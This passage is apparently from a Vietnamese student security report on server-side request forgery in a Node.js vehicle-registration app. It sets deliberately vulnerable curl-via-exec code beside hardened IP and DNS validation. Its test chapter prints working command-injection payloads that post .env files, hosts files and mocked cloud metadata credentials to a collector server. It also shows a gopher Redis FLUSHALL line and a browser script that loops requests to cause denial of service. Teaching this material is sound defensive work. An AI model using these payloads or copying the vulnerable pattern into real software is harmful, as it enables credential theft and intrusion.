+return res.status(400).json({ error: "Phát hiện URL nguy hiểm!" });
+}
+// Vẫn dùng curl (vẫn chết)
+const command = `curl "${imageUrl}"`;
+exec(command, { encoding: 'buffer' }, (error, stdout, stderr) => {
+if (error) {
+return res.status(500).json({
+error: "Lỗi thực thi lệnh",
+details: stderr.toString()
+});
+}
+const base64 = stdout.toString('base64');
+res.json({
+message: "Thực thi curl thành công",
+content: `data:image/jpeg;base64,${base64}`,
+raw_base64: base64 // Dùng cái này nếu muốn decode xem text
+});
+});
+});
+module.exports = router;
+ Nguyênnhân:
+ Tin tưởng vào Blacklist: Blacklist không bao giờ là đủ vì hacker
+luôncócáchviếtkhácchocùngmộtđịachỉIP.
+ Thiếu phân giải DNS: Code chỉ kiểm tra chuỗi ký tự (string
+matching),khôngkiểmtrađịachỉIPthựcsựmàtênmiềntrỏvề.
+ Hậuquả:
+ Hacker dùng Decimal IP: http://2130706433 (Đây là dạng số nguyên
+của127.0.0.1).
+ HackerdùngShortenedIP:http://0/hoặchttp://[::]/.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 22 =====
+13
+ Hacker dùng DNS Rebinding hoặc các domain trỏ về localhost như
+http://localtest.me. -> Kết quả: Vẫn truy cập được vào mạng nội bộ,
+quétcổng(PortScanning)cácdịchvụẩnnhưRedis,MySQL.
+ Kịchbản3:"ProtocolSmuggling"(GopherAttack)
+Lậptrìnhviênđãchặnđượcviệcđọcfile(file://)vàchặnlocalhost,nhưng
+vẫn dùng curl. Hacker chuyển sang tấn công các dịch vụ bên trong (như
+Redis/Memcached)bằnggiaothứcgopher://.
+ Mãcode:
+const express = require('express');
+const router = express.Router();
+const { exec } = require('child_process');
+router.post('/demo-ssrf', (req, res) => {
+const { imageUrl } = req.body;
+// LỖI: Chỉ chặn file://, bỏ quên gopher://, dict://, ldap://
+if (imageUrl.startsWith('file://')) {
+return res.status(400).json({ error: "Không được đọc file hệ
+thống!" });
+}
+// SAI LẦM: Vẫn cho phép curl xử lý các protocol lạ khác
+// Hacker nhập: gopher://localhost:6379/_FLUSHALL (Xóa sạch Redis)
+const command = `curl "${imageUrl}"`;
+exec(command, { encoding: 'buffer' }, (error, stdout, stderr) => {
+if (error) {
+return res.status(500).json({
+error: "Lỗi thực thi lệnh",
+details: stderr.toString()
+});
+}
+const base64 = stdout.toString('base64');
+res.json({
+message: "Thực thi curl thành công",
+content: `data:image/jpeg;base64,${base64}`,
+raw_base64: base64 // Dùng cái này nếu muốn decode xem text
+});
+});
+});
+module.exports = router;
+ Nguyên nhân: Không dùng Whitelist Protocol: Chỉ chặn cái mình biết là
+nguyhiểm(file://),màquênmấtcurlhỗtrợgopher://-mộtgiaothứccực
+mạnhđểtạoracácgóitinTCPtùyý.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 23 =====
+14
+ Hậuquả:
+ TấncôngDatabasenộibộ:HackercóthểtạomộtURLgopherđểgửi
+lệnh đến Redis (thường chạy ở port 6379 không có mật khẩu trong
+mạngnộibộ).
+ Ví dụ: Hacker gửi lệnh để ghi đè file cấu hình SSH hoặc chiếm
+quyền điều khiển server thông qua Cron job, mặc dù ứng dụng web
+khônghềkếtnốitrựctiếpđếnRedis.
+3.2.2. Các giải pháp phòng chống SSRF và quy trình triển khai
+Trước khi đi đến quy trình xử lý toàn diện mà nhóm đã áp dụng, chung
+em xin trình bày các phương pháp kỹ thuật phổ biến để giảm thiểu rủi ro SSRF.
+Tùy vào đặc thù nghiệp vụ, các giải pháp này có thể được sử dụng riêng lẻ hoặc
+kếthợp.
+ Cáckỹthuậtphòngthủcơbản
+ CơchếWhitelist(Danhsáchtrắng-Khuyếnnghịcaonhất)
+Đâylàphươngphápantoànnhất.Thayvìchặncácđịachỉxấu(Blacklist),
+hệthốngchỉchophéptruycậpvàocáctênmiềnđãđượcxácđịnhtrước.
+ Ưuđiểm:Ngănchặntriệtđểmọirequestlạ.
+ Nhược điểm: Thiếu linh hoạt nếu ứng dụng cần tải ảnh từ bất kỳ
+nguồnnàotrênInternet.
+ Vídụminhhọa:
+const allowedDomains = ['drive.google.com', 'imgur.com', 'bucket.aws.com'];
+function checkWhitelist(inputUrl) {
+const url = new URL(inputUrl);
+if (!allowedDomains.includes(url.hostname)) {
+throw new Error("Tên miền không nằm trong danh sách cho phép!");
+}
+}
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 24 =====
+15
+ Kiểmtraphảnhồi(ResponseValidation)
+Ngay cả khi request đã được gửi đi, hệ thống cần kiểm tra dữ liệu trả về
+để đảm bảo đó thực sự là định dạng mong muốn (ví dụ: hình ảnh) chứ không
+phảilàdữliệunhạycảm(nhưfile/etc/passwdhoặcJSONmetadatacủaCloud).
+Vídụminhhọa:
+const response = await axios.get(inputUrl);
+// Chỉ chấp nhận nếu Content-Type là hình ảnh
+if (!response.headers['content-type'].startsWith('image/')) {
+throw new Error("Dữ liệu trả về không hợp lệ!");
+}
+ Tườnglửamạng(NetworkLayerFirewall)
+Cấu hình Firewall (như iptables trên Linux) để chặn server web không
+đượckhởi tạo kết nối đến cácdải mạng nội bộ. Đây là lớp bảo vệcuối cùng nếu
+codebịlỗi.
+ Giảipháptoàndiện:Quytrìnhkiểmtranghiêmngặt
+DoyêucầunghiệpvụcủaứngdụngĐăngkýphươngtiệnlàcầnhỗtrợtải
+ảnh từ nhiều nguồn khác nhau (người dân có thể lưu ảnh trên nhiều nền tảng),
+giảiphápWhitelistlàkhôngkhảthi.
+Vì vậy, nhóm đã xây dựng một quy trình "Blacklist thông minh" kết hợp
+với thư viện chuẩn hóa IP. Quy trình này khắc phục được các nhược điểm của
+việcchặnthủcôngthôngthường.
+ Bước1:HàmkiểmtraIPantoàn(AdvancedIPValidator)
+Thay vì tự liệt kê danh sách IP cấm (dễ bị sót), chung em sử dụng thư
+việnipaddr.jsđểchuẩnhóavàkiểmtraIPtheocácchuẩnRFCquốctế.
+const ipaddr = require('ipaddr.js'); // Thư viện xử lý địa chỉ IP chuẩn IANA
+/**
+* Hàm kiểm tra tính an toàn của IP
+* Logic: Parse IP -> Chuẩn hóa IPv6/IPv4 -> Kiểm tra Range
+*/function isIpSafe(ip) {
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 25 =====
+16
+try {
+let addr = ipaddr.parse(ip);
+// Xử lý trường hợp IPv6 mapped IPv4 (ví dụ: ::ffff:127.0.0.1)
+// Đây là kỹ thuật hacker thường dùng để bypass các bộ lọc chỉ check IPv4
+if (addr.kind() === 'ipv6' && addr.isIPv4MappedAddress()) {
+addr = addr.toIPv4Address();
+}
+const range = addr.range();
+// Danh sách các dải mạng cần chặn (Blacklist Ranges)
+const blockedRanges = [
+'loopback', // 127.0.0.0/8, ::1 (Localhost)
+'private', // 10.x, 172.16.x, 192.168.x (Mạng nội bộ)
+'linkLocal', // 169.254.0.0/16 (AWS/GCP Metadata Service - Rất
+quan trọng)
+'uniqueLocal', // Dải Private của IPv6
+'unspecified' // 0.0.0.0
+];
+// Nếu IP thuộc dải cấm -> Trả về false (Không an toàn)
+return !blockedRanges.includes(range);
+} catch (e) {
+return false; // Nếu lỗi parse, mặc định coi là không an toàn
+}
+}
+ Bước2:Logicxửlýantoàn(SecureController)
+Quy trình được thực hiện tuần tự theo mô hình Defense-in-Depth (Bảo
+mậtchiềusâu):
+ValidateURL=>PhângiảiDNS=>KiểmtraIP(Bước1)=>Tảiantoàn.
+const dns = require('dns');
+const { promisify } = require('util');
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 26 =====
+17
+const lookup = promisify(dns.lookup);
+const axios = require('axios');
+const { URL } = require('url');
+exports.secureUploadFromUrl = async (req, res) => {
+const { imageUrl } = req.body;
+try {
+// 1. Validate Input: Chỉ chấp nhận giao thức HTTP/HTTPS
+const parsedUrl = new URL(imageUrl);
+if (!['http:', 'https:'].includes(parsedUrl.protocol)) {
+return res.status(400).json({ error: "Giao thức không hợp lệ! Chỉ chấp
+nhận HTTP/HTTPS." });
+}
+// 2. DNS Resolution: Phân giải hostname thành IP thực tế
+// Bước này ngăn chặn việc dùng tên miền giả (VD: localtest.me trỏ về
+127.0.0.1)
+const { address: resolvedIP } = await lookup(parsedUrl.hostname);
+console.log(`[INFO] Domain: ${parsedUrl.hostname} -> Resolved IP:
+${resolvedIP}`);
+// 3. IP Filtering: Kiểm tra IP dựa trên logic chuẩn hóa của Bước 1
+if (!isIpSafe(resolvedIP)) {
+console.warn(`[SECURITY ALERT] SSRF Attack detected from IP:
+${req.ip}`);
+return res.status(403).json({ error: "Truy cập vào tài nguyên nội bộ
+bị từ chối!" });
+}
+// 4. Safe Fetching: Thực hiện request với cấu hình bảo mật cao
+const response = await axios.get(imageUrl, {
+responseType: 'arraybuffer',
+timeout: 5000, // Set timeout 5s để tránh tấn công từ chối dịch
+vụ (DoS)
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 27 =====
+18
+maxRedirects: 0 // QUAN TRỌNG: Tắt redirect để chống bypass
+});
+// Chuyển đổi dữ liệu sang Base64 để trả về client
+const base64 = Buffer.from(response.data).toString('base64');
+return res.status(200).json({
+message: "Tải ảnh an toàn thành công!",
+data: `data:${response.headers['content-type']};base64,${base64}`
+});
+} catch (error) {
+// Xử lý lỗi chi tiết
+if (error.code === 'ENOTFOUND') return res.status(400).json({ error:
+"Không tìm thấy tên miền." });
+return res.status(400).json({ error: "Không thể tải ảnh hoặc URL không an
+toàn." });
+}
+};
+ Phântíchhiệuquảkỹthuật:
+ Standardized IP Validation (ipaddr.js): Việc sử dụng thư viện thay vì
+Regex hay Hardcoded List giup loại bỏ rủi ro do con người bỏ sót
+các dải IP đặc biệt. Hệ thống tự động nhận diện chính xác các dải
+mạng Private, Link-local (nguy hiểm trên môi trường Cloud) và
+Loopback.
+ IPv6 Mapped IPv4 Handling: Hệ thống xử lý triệt để kỹ thuật lách
+luật bằng cách dùng địa chỉ IPv6 ánh xạ (ví dụ ::ffff:127.0.0.1). Nếu
+không chuẩn hóa về IPv4 trước khi kiểm tra, kẻ tấn công có thể
+bypassbộlọcdễdàng.
+ DNS Resolution: Việc phân giải ra IP trước khi thực hiện request
+giup ngăn chặn các kỹ thuật "DNS Rebinding" hoặc sử dụng các tên
+miềncôngcộngtrỏvềIPnộibộ(nhưnip.io,localtest.me).
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 28 =====
+19
+ Disable Redirects (maxRedirects: 0): Ngăn chặn kẻ tấn công cung
+cấp một URL hợp lệ (ví dụ google.com) để vượt qua bước kiểm tra
+IPbanđầu,nhưngsauđóserverđíchlạitrảvềmã301chuyểnhướng
+về127.0.0.1.
+ DoS Protection (Timeout): Thiết lập thời gian chờ (5 giây) giup bảo
+vệ Server không bị treo tài nguyên (Starvation) nếu kẻ tấn công trỏ
+vàomộtportbịblockhoặcserverphảnhồichậm.
+3.3. Triển khai các lớp bảo mật định danh
+Để hoàn thiện hệ thống theo kiến truc Defense in Depth, nhóm tích hợp
+thêmlớpbảovệtạicổngđăngnhập.
+ Tại phía Frontend (React), sau khi người dùng click "I'm not a robot",
+Google trả về một recaptchaToken. Token này được gửi về Backend để xác
+thực.
+ Đăng ký 2FA (Tạo mã QR): Khi người dùng bật 2FA, server tạo ra một
+secretkeyvàchuyểnthànhmãQR.
+3.4. Tổng kết chương
+Trong chương này, nhóm đã hoàn thành việc xây dựng các module bảo
+mật quan trọng. Việc kết hợp giữa Input Validation + DNS Resolution + IP
+FilteringđãloạibỏtriệtđểnguycơSSRFtrongchứcnăngđăngkýphươngtiện.
+Đồng thời, việc bổ sung Captcha và 2FA giup hệ thống đạt chuẩn bảo mật cao,
+sẵnsàngchoviệckiểmthửthựctếởchươngtiếptheo.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 29 =====
+20
+CHƯƠNG 4: THỰC NGHIỆM VÀ ĐÁNH GIÁ KẾT QUẢ
+4.1. Môi trường và kịch bản thử nghiệm
+Để kiểm chứng tính hiệu quả của các giải pháp bảo mật đã đề xuất, nhóm
+chungemthiếtlậpmộtmôitrườnggiảlậptấncôngvớicácthànhphầnsau:
+Hình 4. 1:GiaodiệnchứcnăngThêmphươngtiệnmớiápdụngphòngchống
+lỗibảomậtSSRF.
+4.1.1. Cấu hình môi trường
+Web Server (Target App): Ứng dụng "Đăng ký phương tiện" chạy trên
+localhost:3000. Đây lànơi chứalỗ hổng(khichưavá)vàgiải phápbảo mật (sau
+khivá).
+ Internal Service (Mục tiêu giả định): Một HTTP Server đơn giản chạy trên
+cổng localhost:8080, đóng vai trò là một dịch vụ nội bộ nhạy cảm (ví dụ:
+Database Dashboard hoặc trang Admin nội bộ). Server này chứa một file
+secret.txtvớinộidung:"TOPSECRET:Dữliệucôngdânquantrọng".
+ Attacker:SửdụngcôngcụPostmanhoặctrìnhduyệtwebđểgửicácpayload
+tấncông.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 30 =====
+21
+4.1.2. Các kịch bản kiểm thử
+Chung em sẽ tiến hành kiểm thử theo phương pháp hộp xám (Gray-box
+testing),thựchiệnlầnlượttrênhaiphiênbảncủaứngdụng:
+ Phiênbản1:ChưaápdụngcơchếchốngSSRF(VulnerableCode).
+ Phiênbản2:ĐãápdụngcơchếlọcIPvàDNSResolution(SecureCode).
+4.2. Kết quả thử nghiệm tấn công SSRF
+4.2.1. Cấp độ 0: Tải ảnh hợp lệ
+ Input:URLảnhcôngkhai:
+https://daiphatvienthong.vn/upload/hinhanh/1108-decal-xe-o-to-vf3.jpg
+ Kếtquảmongđợi:Hệthốngtảiảnhthànhcôngvàhiểnthịlêngiaodiện.
+ Kếtquảthựctế:
+ HTTPStatus:200OK
+ Response:Dữliệunhịphâncủahìnhảnh.
+ Nhậnxét:Chứcnănghoạtđộngđungnghiệpvụ.
+Hình 4. 2:Ảnhkếtquảkịchbảntảiảnhhợplệ.
+4.2.2. Cấp độ 1: Đánh cắp mã nguồn và cấu hình
+Hacker lợi dụng việc Server có quyền đọc file trên chính ổ cứng của nó
+(quyền File System). Thông qua giao thức file://, hacker biến ứng dụng web
+thànhmộtcôngcụđọcfiletừxa(FileViewer).
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 31 =====
+22
+Bước 1: Gửi payload tới server website để lấy cấu truc thư mục và gửi đến
+servercủahacker:
+google.com"&dir|curl-XPOST--data-binary@-http://localhost:4000/thu-
+thap&echo"
+Hình 4. 3:Ảnhthựchiệngửipayload.
+Hình 4. 4:Kếtquảcấutrúcthưmụccủawebsiteđượcgửitớiserverhacker.
+Bước 2:Thựchiệnđọcdữliệutừfilemongmuốn.
+ Đọcfilebiếnmôitrường(.env):
+Đây là mục tiêu số 1 của mọi hacker khi phát hiện lỗi LFI. File .env
+khôngchứacode,nóchứachìakhóa.
+ Gửipayload:
+http://google.com"&curl-XPOST-d@.envhttp://localhost:4000/thu-thap&
+echo"
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 32 =====
+23
+Hình 4. 5:Thôngtinfile.envmàhackernhậnđược.
+ Giải thích: File này chứa DB_PASSWORD, AWS_ACCESS_KEY,
+JWT_SECRET.
+ CóDBPassword: Hacker đăng nhập thẳng vào Database, dump toàn
+bộdữliệukháchhàng.
+ CóJWTSecret:Hackertựtạotoken,đăngnhậpvàotàikhoảnAdmin
+củahệthốngmàkhôngcầnmậtkhẩu.
+ Đọcfilecấuhìnhpackage.json:
+ Gửipayload:
+http://google.com"&curl-XPOST-d@package.jsonhttp://localhost:4000/thu-
+thap&echo"
+Hình 4. 6:KếtquảHackernhậnđượckhigọilệnhđọcfilepackage.json.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 33 =====
+24
+ Giảithích:Hackermuốnbiết"đốithủ"làai.Filenàychobiết:
+ Projecttêngì,tácgiảlàai(đểsocialengineering).
+ Quan trọng nhất: Các thư viện (dependencies) và phiên bản cụ thể.
+Ví dụ: Nếu hacker thấy website dùng axios: "0.18.0", hắn sẽ tra cứu
+xem phiên bản cũ này có lỗi bảo mật nào đã công bố (CVE) để tấn
+côngtiếp.
+ Đọcfilecấuhìnhmạng(hosts):
+ Gửipayload(Windows):
+google.com"&curl-XPOST-d@C:/Windows/System32/drivers/etc/hosts
+http://localhost:4000/thu-thap&echo"
+Hình 4. 7:KếtquảHackernhậnđượckhigọilệnhđọccấuhìnhmạng.
+ Giải thích: Server thường giao tiếp với các máy chủ nội bộ khác qua tên
+miền riêng (ví dụ: db-prod.internal, payment-gateway.local). File này lộ
+rabản đồ mạngnội bộ, giup hackerxác địnhmục tiêu tiếp theo để "nhảy
+cóc"(Pivot).
+ ĐọcfileSSHKey(TrênLinux/Mac)
+ Gửipayload:
+file:///root/.ssh/id_rsahoặcfile:///home/user/.ssh/id_rsa
+ Giải thích: Đây là chìa khóa vạn năng. Nếu lấy được nội dung file này
+(Private Key), hacker có thể dùng nó để SSH (truy cập từ xa) vào server
+vớiquyềncaonhấtmàkhôngcầnbiếtmậtkhẩulàgì.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 34 =====
+25
+4.2.3. Cấp độ 2: Quét và tấn công mạng nội bộ
+Mạng nội bộ (Intranet/LAN) thường được ví như "vùng an toàn" sau bức
+tường lửa (Firewall). Bên ngoài không thể vào, nhưng Server của chung ta đang
+nằmởbêntrong.HackerdùngServercủachungtalàm"bànđạp"đểsoimóicác
+dịchvụmàFirewallđangbảovệ.
+ QuétcổngDatabase(MySQL/Postgres):
+ Gửipayload:
+ MySQL:
+google.com"&powershell-Command"try{Invoke-WebRequest-Uri
+http://localhost:3306}catch{$_.Exception.Message|Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST}"&echo"
+ PostgreSQL:
+google.com"&powershell-Command"try{Invoke-WebRequest-Uri
+http://localhost:5432}catch{$_.Exception.Message|Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST}"&echo"
+Hình 4. 8:KếtquảHackernhậnđượckhigọilệnhkiểmtraMySQL.
+Hình 4. 9:KếtquảHackernhậnđượckhigọilệnhkiểmtảPostpreSQL.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 35 =====
+26
+ Phântíchkếtquả:
+ Lỗi ECONNREFUSED/ "Unable to connect to the remote server":
+Cổngđóng,khôngcódịchvụ.
+ Lỗi Parse Error/ Ký tự lạ/ "The underlying connection was closed:
+An unexpected error occurred on a receive": Trung mánh! Điều này
+nghĩa là Server đã kết nối thành công tới Database, nhưng Database
+trảvềdữliệudạngbinary(khôngphảiHTTP)nênaxiosbáolỗiparse.
+Hackerxácnhậnđược:"TạiđâycómộtDatabaseđangchạy".
+ TruycậptrangquảntrịRouter(Modem):
+ Gửipayload:
+google.com"&powershell-Command"try{Invoke-WebRequest-Uri
+http://192.168.1.1}catch{$_.Exception.Message|Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST}"&echo"
+hoặc
+google.com"&powershell-Command"try{Invoke-WebRequest-Uri
+http://192.168.0.1}catch{$_.Exception.Message|Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST}"&echo"
+Hình 4. 10:Kếtquảkhichạyhttp://192.168.1.1.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 36 =====
+27
+Hình 4. 11:Kếtquảkhichạyhttp://192.168.0.1.
+ Giải thích:Nếu Serverchạy tại máycánhân hoặcvăn phòngnhỏ, IPnày
+trỏ về Modem Wifi. Hacker có thể thấy trang đăng nhập router và thử
+các mật khẩu mặc định (admin/admin) để chiếm quyền mạng internet
+củanơiđó.
+ “Theremoteserverreturnedanerror:(401)Unauthorized.”:tứcđang
+truycậprouter.
+ “Unabletoconnecttotheremoteserver”:tứckhôngtruycậprouter.
+4.2.4. Cấp độ 3: Tấn công hạ tầng cloud
+Đây là kịch bản "ác mộng" với các hệ thống chạy trên AWS, Google
+Cloud, Azure. Các nhà cung cấp Cloud có một tính năng gọi là Instance
+Metadata Service (IMDS) chạy tại IP cố định 169.254.169.254. Nó cung cấp
+thôngtincấuhìnhchochínhmáychủđó.GettyImages
+ Dowebsitehiệntạiđangchạytrênlocalhost,nênnhómchungemquyếtđịnh
+tạocodeđểmôphỏngserver:
+// ============================================================
+// GIẢ LẬP AWS METADATA SERVICE (MOCKING)
+// Mô phỏng địa chỉ: 169.254.169.254
+// ============================================================
+// 1. Giả lập lấy User Data (Script khởi tạo)
+app.get('/latest/user-data', (req, res) => {
+console.log(" CẢNH BÁO: Có kẻ đang cố đọc User Data!");
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 37 =====
+28
+res.send(`
+#!/bin/bash
+# Script cài đặt server
+echo "Setting up database..."
+export DB_PASSWORD="SuperSecretPassword123" # <--- Lộ mật khẩu ở đây
+export API_KEY="AKIAIOSFODNN7EXAMPLE" # <--- Lộ API Key
+`);
+});
+// 2. Giả lập lấy Tên Role (IAM)
+app.get('/latest/meta-data/iam/security-credentials/', (req, res) => {
+res.send('admin-role-production'); // Trả về tên role
+});
+// 3. Giả lập lấy Credential (CHÌA KHÓA VẠN NĂNG)
+app.get('/latest/meta-data/iam/security-credentials/admin-role-production', (req,
+res) => {
+console.log(" NGUY HIỂM: Hacker đang đánh cắp AWS Keys!");
+res.json({
+"Code": "Success",
+"LastUpdated": new Date().toISOString(),
+"Type": "AWS-HMAC",
+"AccessKeyId": "ASIAIOSFODNN7EXAMPLE", // Key ID giả
+"SecretAccessKey": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY", // Key Bí
+mật giả
+"Token": "IQoJb3JpZ2luX2VjEIf..........", // Token phiên làm việc
+"Expiration": new Date(Date.now() + 3600000).toISOString()
+});
+});
+// ============================================================
+// 3. GIẢ LẬP GOOGLE CLOUD METADATA (MỚI THÊM)
+// ============================================================
+app.get('/computeMetadata/v1/project/project-id', (req, res) => {
+// Google Cloud bắt buộc phải có Header này để chống SSRF cơ bản
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 38 =====
+29
+// Hacker dùng Command Injection nên dễ dàng thêm Header này vào
+const flavor = req.headers['metadata-flavor'];
+if (flavor !== 'Google') {
+return res.status(403).send("Missing Metadata-Flavor: Google header");
+}
+console.log(" CẢNH BÁO: Hacker đang giả danh Google Cloud để lấy Project
+ID!");
+res.send('vnecarid-production-project-id-999');
+});
+ LấyUserData(AWS):
+ Gửipayload:
+google.com"&powershell-Command"$data=(Invoke-WebRequest-Uri
+http://localhost:4000/latest/user-data).Content;Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST-Body$data"&echo"
+Hình 4. 12:KếtquảHackernhậnđượckhigọilệnhlấyUserDatatừAWS.
+ Giải thích: User Data là script chạy tự động khi khởi tạo server lần đầu.
+Các Dev lười biếng thường hard-code mật khẩu admin, key API ngay
+trongscriptnày.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 39 =====
+30
+ LấyCredentials(AWSIAMRole):
+ Gửipayload:
+google.com"&powershell-Command"$data=(Invoke-WebRequest-Uri
+http://localhost:4000/latest/meta-data/iam/security-credentials/admin-role-
+production).Content;Invoke-WebRequest-Urihttp://localhost:4000/thu-thap-
+MethodPOST-Body$data"&echo"
+Hình 4. 13:KếtquảHackernhậnđượckhigọilệnhCredential.
+ Hậuquả:Trảvề3thôngsố:AccessKeyId,SecretAccessKey,vàToken.
+ Kịchbảnthựctế:Hackercopy3dòngnàyvềmáyhắn->CấuhìnhAWS
+CLI=>HắnchínhthứctrởthànhAdmincủaServerchungta.Hắncóthể
+tắtserver,xóabackup,hoặcbậthàngngànmáyảokhácđểđàotiềnảovà
+chungtasẽnhậnhóađơntỷđồngvàocuốitháng.
+ LấythôngtinProject(GoogleCloud):
+ Gửipayload:
+google.com"&powershell-Command"$datgoogle.com"&powershell-
+Command"$data=(Invoke-WebRequest-Uri
+http://localhost:4000/computeMetadata/v1/project/project-id-Headers
+@{'Metadata-Flavor'='Google'}).Content;Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST-Body$data"&echo"a=
+(Invoke-WebRequest-Urihttp://localhost:4000/latest/meta-
+data/iam/security-credentials/admin-role-production).Content;Invoke-
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 40 =====
+31
+WebRequest-Urihttp://localhost:4000/thu-thap-MethodPOST-Body
+$data"&echo"
+Hình 4. 14:KếtquảHackernhậnđượckhigọilệnhlấythôngtinProject.
+ Giải thích: Tương tự AWS, Google Cloud cũng lộ các thông tin định
+danhdựán,giuphackermởrộngbềmặttấncông.
+4.2.5. Cấp độ 4: Ẩn danh và bypass
+Hacker biến Server của chung ta thành "Kẻ thế thân" (Proxy). Mọi hành
+độngxấuxasẽđượcthựchiệndướidanhnghĩaIPcủaServerchungta.
+ GiấuđịachỉIPthật(IPMasking):
+ Gửipayload:
+google.com"&powershell-Command"Invoke-WebRequest-Uri
+http://localhost:4000/thu-thap-MethodPOST-Body(Invoke-WebRequest-
+Urihttps://api.ipify.org?format=json).Content"&echo"
+Hình 4. 15:KếtquảHackernhậnđượckhigọilệnhkiểmtraIPwebsite.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 41 =====
+32
+ Kết quả: Web đích sẽ thấy IP của Server chung ta truy cập, không phải
+IPcủahacker.
+ Ứngdụngxấu:HackerdùngservercủachungtađểtấncôngDDoStrang
+web khác, hoặc click tặc quảng cáo. Khi cảnh sát điều tra, họ sẽ tìm đến
+chungta.
+4.2.6. Cấp độ 5: Tấn công từ chối dịch vụ
+Không cần đánh cắp dữ liệu, hacker chỉ muốn "giết" server của website
+bằngcáchlàmcạnkiệttàinguyên(RAM,CPU,NetworkSockets).
+ Tảifilesiêunặng(OOMAttack-OutofMemory)
+ Gửipayload:
+http://localhost:3000/api/vehicles/demo-
+ssrf?url=http://localhost:4000/boom.bin
+ Giải thích: Code axios hoặc fetch thông thường sẽ cố gắng tải toàn bộ
+nội dung file vào bộ nhớ RAM trước khi xử lý. Khi file 10GB được tải
+về, RAM serverbị tràn ngay lập tức ->Ứng dụng Node.js bị Crash (sập)
+dolỗi"Heapoutofmemory".
+ TấncôngLoopvôtận(Self-DoS)
+ Payload:mởconsoletrêntrìnhduyệtvànhập:
+console.log(" Bắt đầu tấn công DoS...");
+setInterval(() => {
+fetch("http://localhost:3000/api/vehicles/demo-
+ssrf?url=http://localhost:3000/api/vehicles/demo-
+ssrf?url=http://localhost:3000/api/vehicles/demo-ssrf")
+.catch(e => console.log("Server đang chết dần..."));
+}, 50);
+ Giải thích: Server tự gọi chính nó, rồi lại tự gọi tiếp... tạo ra một vòng
+lặp vô tận các kết nối (request). Mỗi kết nối chiếm dụng một "Socket".
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 42 =====
+33
+Khi hết Socket, server không thể phục vụ người dùng bình thường được
+nữa=>Treotoànhệthống.
+Hình 4. 16:KếtquảHackernhậnđượckhigọilệnhhackLoopvôtận.
+4.3. Đánh giá tổng quát
+Dựa trên các kết quả thực nghiệm trên, nhóm đã tổng hợp bảng đánh giá
+hiệuquảcủagiảipháp:
+Bảng 4. 1:Bảngđánhgiákếtquảthựcnghiệmcácgiảipháp.
+Tiêu chí Hệ thống cũ (Vulnerable) Hệ thống mới (Secured) Đánh giá
+Chứcnăngtải
+ảnh Hoạtđộng Hoạtđộng Tươngđương
+ChốngSSRF
+(Localhost)
+Thấtbại(Lộdữ
+liệu)
+Thànhcông
+(Chặn403) Tốt
+ChốngBypass
+(HexIP) Thấtbại Thànhcông Tốt
+ChốngBrute-
+force
+Yếu(Chỉdựavào
+password)
+Mạnh(Captcha+
+2FA) Tốt
+Hiệunăngxửlý Nhanh Chậmhơnkhông
+đángkể(dothêm
+Chấpnhậnđược
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 43 =====
+34
+bướcDNS
+lookup)
+ Nhận xét chung: Giải pháp đã giải quyết triệt để vấn đề SSRF bằng cách kiểm
+soát chặt chẽ đầu vào và quá trình phân giải tên miền. Việc kết hợp "Input
+Validation" và "Network Layer Filtering" (kiểm tra IP sau phân giải) chứng
+minh hiệu quả cao hơn hẳn so với việc chỉ dùng Regex để so sánh chuỗi URL
